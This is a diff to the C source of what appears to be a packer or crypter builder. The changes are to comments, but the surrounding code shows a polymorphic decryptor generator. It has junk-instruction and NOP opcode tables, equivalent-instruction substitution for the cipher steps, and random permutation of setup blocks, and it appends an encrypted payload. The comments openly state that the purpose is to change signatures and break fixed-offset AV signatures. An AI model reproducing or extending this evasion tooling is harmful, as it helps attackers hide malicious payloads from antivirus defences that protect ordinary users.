@@ -43,8 +43,8 @@
 #include <intrin.h>
 #include <string.h>
 
-/* rolled our own xorshift here — same as Crypto.c/Common.c, keeps the
- * builder from having two separate PRNG states running at the same time */
+/* Separate xorshift stream so mutation choices do not disturb Crypto.c's
+ * Builder PRNG state. */
 static unsigned int g_mut_rand_state = 0;
 
 /* Xorshift sticks at zero — an unseeded state is drawn from the TSC instead of
@@ -101,11 +101,10 @@ typedef struct _SETUP_BLOCK {
  *  The x64 processor recognizes many different NOP forms:
  *  - 1-byte: 0x90 (classic NOP)
  *  - 2-byte: 0x66 0x90 (NOP with operand-size prefix)
- *  - 3-byte: 0x0F 0x1F 0x00 (official multi-byte NOP)
- *  - up to 9 bytes
+ *  - 3–5-byte: 0F 1F ... official multi-byte NOP forms
  *
- *  We use various variants so that even NOPs look different
- *  in subsequent mutations.
+ *  The table implements only 1–5 byte forms; even small variants make NOP
+ *  padding look different between mutations.
  * ============================================================ */
 static const BYTE NOP_1[] = {0x90};
 static const BYTE NOP_2[] = {0x66, 0x90};
@@ -136,13 +135,13 @@ typedef struct _JUNK_INSTR {
 /*
  * NOTE: We do NOT use push rax / pop rax as junk code!
  * AL is part of RAX and stores a byte during decryption.
- * All entries below operate on registers that are NOT live
- * (not used) in the decryptor: RBX, R10, R11, R12, R13.
- * test/xchg/mov reg,reg are pure no-ops (same value written back).
- * push/pop pairs restore the register – safe even for callee-saved R12/R13.
+ * Junk is inserted only where these registers do not hold live decryptor
+ * state: RBX, R10, R11, R12, R13. test writes flags but leaves the register
+ * value unchanged; xchg/mov reg,reg are value no-ops. push/pop pairs preserve
+ * the register, including callee-saved R12/R13.
  */
 
-/* ---- RBX (caller-saved) ---- */
+/* ---- RBX (callee-saved/nonvolatile; push/pop preserves it) ---- */
 static const BYTE JUNK_PUSH_POP_RBX[] = {0x53, 0x5B};            /* push rbx; pop rbx   */
 static const BYTE JUNK_XCHG_RBX[]     = {0x48, 0x87, 0xDB};      /* xchg rbx, rbx       */
 static const BYTE JUNK_LEA_RBX[]      = {0x48, 0x8D, 0x1B};      /* lea rbx, [rbx]      */
@@ -199,9 +198,9 @@ static const JUNK_INSTR JUNK_TABLE[] = {
  *  Instead of "xor al, imm8" we can use another instruction
  *  sequence that gives the SAME result. Example:
  *
- *    xor al, K  <==>  not al ; and al, ~K ; ... (different variants)
- *    sub al, K  <==>  add al, (256-K)  (because arithmetic mod 256)
- *    ror al, N  <==>  shl al, (8-N) ; shr + or (emulate rotation)
+ *    xor al, K  <==>  not al ; xor al, ~K  (or push/mov/xor/pop)
+ *    sub al, K  <==>  add al, (256-K)  (mod 256) or neg/add/neg
+ *    ror al, N  <==>  rol al, (8-N) or ror al, cl
  *
  *  These equivalences are used RANDOMLY – each run can use
  *  a different variant, changing signatures.
@@ -439,14 +438,14 @@ static int InsertRandomNop(BYTE *out, int offset) {
  *
  *  Algorithm:
  *  ---------
- *  1. Copy the 4 setup blocks (B, C, D, E) from the template
- *  2. Randomly PERMUTE them (Fisher-Yates — 24 orderings)
- *  3. Insert junk code before every block and between instructions
+ *  1. Copy B/C setup blocks from the template; synthesize D/E
+ *  2. Randomly PERMUTE all four blocks (Fisher-Yates — 24 orderings)
+ *  3. Insert junk code before setup blocks and before the loop
  *  4. Emit decryption loop instructions, randomly choosing
  *     equivalent variants for each cipher instruction
- *  5. Insert NOPs between instructions
- *  6. Patch the payload length (mov edx), keys (KEY1-KEY4, ROT_BITS)
- *     and the loop jump (jne); RCX is supplied by the caller
+ *  5. Insert NOPs between loop instructions
+ *  6. Emit key immediates and compute the loop jump; patch only the
+ *     payload length in block B. RCX is supplied by the caller
  *  7. Append encrypted payload at the end
  * ============================================================ */
 BOOL MutateDecryptor(const BYTE *pEncPayload, SIZE_T payloadLen,
@@ -460,7 +459,7 @@ BOOL MutateDecryptor(const BYTE *pEncPayload, SIZE_T payloadLen,
 
   /* Verify the template bytes we are about to copy/patch match the expected
    * opcodes.  If MASM changes instruction encoding (e.g. after a toolchain
-   * update), this catches the mismatch at build time instead of silently
+   * update), this catches the mismatch at pack time instead of silently
    * producing a broken decryptor stub.
    *
    * Block B @ TMPL_BLOCK_B_OFF=0: mov edx, imm32  → first byte must be 0xBA
@@ -491,8 +490,8 @@ BOOL MutateDecryptor(const BYTE *pEncPayload, SIZE_T payloadLen,
    *  Block D (3B): xor r10d, r10d  – independent, no-op for decryptor
    *  Block E (3B): xor r11d, r11d  – independent, no-op for decryptor
    *
-   *  Blocks D and E use registers not live in the decryptor (R10, R11).
-   *  They exist purely to increase preamble length variance and shuffle
+   *  Blocks D and E touch R10/R11 only where those registers do not hold live
+   *  decryptor state. They exist purely to increase preamble variance and shuffle
    *  entropy: 4! = 24 possible orderings vs. the previous 2.
    *  Combined with inter-block junk, the offset of loopStartOffset
    *  varies widely across builds — breaks fixed-offset AV signatures.
@@ -685,7 +684,7 @@ BOOL MutateDecryptor(const BYTE *pEncPayload, SIZE_T payloadLen,
   buf[pos++] = 0xC3;
 
   /* ===========================================================
-   *  STEP 5: Patching offsets and keys
+   *  STEP 5: Patch payload length; key/jump immediates were emitted above
    * =========================================================== */
 
   /* Size of the mutated stub (before adding the payload) */
